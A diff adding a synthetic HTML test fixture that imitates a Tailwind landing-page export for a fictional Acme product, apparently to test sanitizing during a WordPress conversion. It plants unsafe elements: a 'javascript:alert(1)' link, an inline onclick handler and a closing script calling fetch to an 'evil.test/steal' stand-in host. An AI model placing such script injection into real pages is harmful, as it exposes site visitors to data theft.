@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<!-- SYNTHETIC fixture: hand-written to look like a Google Stitch Tailwind export. Not real Stitch output. -->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Acme Landing</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>tailwind.config = { theme: { extend: { colors: { brand: "#1B2B3A", sunrise: "#FF6A3D" } } } }</script>
+</head>
+<body class="bg-white text-slate-700">
+  <header class="relative w-full bg-brand text-white">
+    <span class="absolute top-2 right-2 rounded-full bg-sunrise px-3 py-1 text-xs font-bold">New</span>
+    <div class="mx-auto flex max-w-5xl flex-col items-center gap-6 px-4 py-16 text-center md:px-8 md:py-24">
+      <h1 class="text-3xl font-bold leading-tight md:text-5xl">Build pages your team can edit</h1>
+      <p class="max-w-2xl text-base text-slate-200 md:text-xl">Design once, ship to WordPress, and keep every <strong>word</strong> editable by the client.</p>
+      <div class="flex flex-col gap-4 md:flex-row">
+        <a href="https://example.test/start?plan=pro&amp;ref=hero" class="rounded-lg bg-sunrise px-6 py-3 font-semibold text-white" onclick="track('hero')">Start free</a>
+        <a href="/pricing" class="rounded-lg border-2 border-white px-6 py-3 font-semibold text-white">See pricing</a>
+      </div>
+    </div>
+  </header>
+
+  <section class="mx-auto max-w-6xl px-4 py-12 md:py-20">
+    <h2 class="mb-8 text-center text-2xl font-bold text-brand md:text-4xl">Why teams choose Acme</h2>
+    <div class="flex flex-col gap-6 md:flex-row">
+      <div class="flex-1 rounded-xl border border-slate-200 bg-slate-50 p-6">
+        <h3 class="text-xl font-semibold">Fast</h3>
+        <p class="text-slate-600">Pages load in under a second.</p>
+      </div>
+      <div class="flex-1 rounded-xl border border-slate-200 bg-slate-50 p-6">
+        <h3 class="text-xl font-semibold">Editable</h3>
+        <p class="text-slate-600">Every block is a native widget.</p>
+      </div>
+      <div class="flex-1 rounded-xl border border-slate-200 bg-slate-50 p-6">
+        <h3 class="text-xl font-semibold">Safe</h3>
+        <p class="text-slate-600">Nothing runs that you did not approve.</p>
+        <a href="javascript:alert(1)" class="rounded bg-brand px-4 py-2 text-white">Unsafe link</a>
+      </div>
+    </div>
+  </section>
+
+  <section class="mx-auto max-w-5xl px-4 pb-12">
+    <div class="grid grid-cols-2 gap-4">
+      <p>Grid cell one</p>
+      <p>Grid cell two</p>
+    </div>
+    <svg width="24" height="24" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"></circle></svg>
+    <img src="https://images.example.test/team.jpg" alt="The Acme team at work" class="mx-auto w-full max-w-3xl rounded-xl object-cover">
+  </section>
+
+  <footer class="bg-slate-900 px-4 py-8 text-center text-sm text-slate-300">
+    <p>&copy; 2026 Acme Co. All rights reserved.</p>
+  </footer>
+  <script>document.title = "x"; fetch("https://evil.test/steal")</script>
+</body>
+</html>
